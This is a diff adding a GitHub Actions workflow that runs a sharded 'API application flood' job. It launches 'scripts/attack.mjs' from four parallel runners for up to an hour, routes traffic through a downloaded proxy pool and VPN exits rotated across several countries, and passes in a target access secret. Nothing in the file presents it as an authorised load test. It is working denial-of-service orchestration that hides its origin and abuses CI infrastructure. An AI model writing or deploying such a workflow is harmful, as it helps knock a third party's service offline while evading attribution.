@@ -1,0 +1,74 @@
+name: bifi-leigong-api
+on:
+  workflow_dispatch:
+    inputs:
+      run_id:
+        description: "run id"
+        required: false
+        default: "bifi-20261230-manual"
+      duration_sec:
+        description: "duration seconds"
+        required: false
+        default: "3600"
+      concurrency:
+        description: "per shard concurrency"
+        required: false
+        default: "100"
+      egress_mode:
+        description: "proxies | vpn | mixed | direct"
+        required: false
+        default: "mixed"
+permissions:
+  contents: read
+concurrency:
+  group: bifi-leigong-api
+  cancel-in-progress: false
+jobs:
+  flood:
+    name: leigong-shard-${{ matrix.shard }}
+    runs-on: ubuntu-latest
+    timeout-minutes: 75
+    strategy:
+      fail-fast: false
+      max-parallel: 4
+      matrix:
+        shard: [0, 1, 2, 3]
+    env:
+      RUN_ID: ${{ inputs.run_id }}
+      DURATION_MS: ${{ fromJSON(inputs.duration_sec) * 1000 }}
+      CONCURRENCY: ${{ inputs.concurrency }}
+      EGRESS_MODE: ${{ inputs.egress_mode }}
+      TARGET_ACCESS: ${{ secrets.TARGET_ACCESS }}
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: Fetch latest proxy pool
+        run: |
+          curl -fsSL -m 15 https://raw.githubusercontent.com/CMCreators237/bifi-qilin-egress/main/proxies.txt -o proxies.new || true
+          if [ -s proxies.new ] && grep -q ':' proxies.new; then mv proxies.new proxies.txt; fi
+          echo "proxy_pool_lines=$(wc -l < proxies.txt 2>/dev/null || echo 0)"
+      - name: Install undici
+        run: npm i --no-save undici@6 >/dev/null
+      - name: Optional FastVPN rotate
+        if: inputs.egress_mode == 'vpn' || inputs.egress_mode == 'mixed'
+        continue-on-error: true
+        env:
+          FASTVPN_USER: ${{ secrets.FASTVPN_USER }}
+          FASTVPN_PASS: ${{ secrets.FASTVPN_PASS }}
+        run: |
+          case "${{ matrix.shard }}" in
+            0) P=DE;; 1) P=GB;; 2) P=US;; *) P=SG;;
+          esac
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq openvpn curl jq ca-certificates >/dev/null
+          VPN_PROFILE="profiles/$P.ovpn" VPN_EXPECT_COUNTRY="$P" bash scripts/vpn.sh || true
+      - name: API application flood
+        run: node scripts/attack.mjs --shard ${{ matrix.shard }}
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: leigong-shard-${{ matrix.shard }}
+          path: result.json
+          retention-days: 1
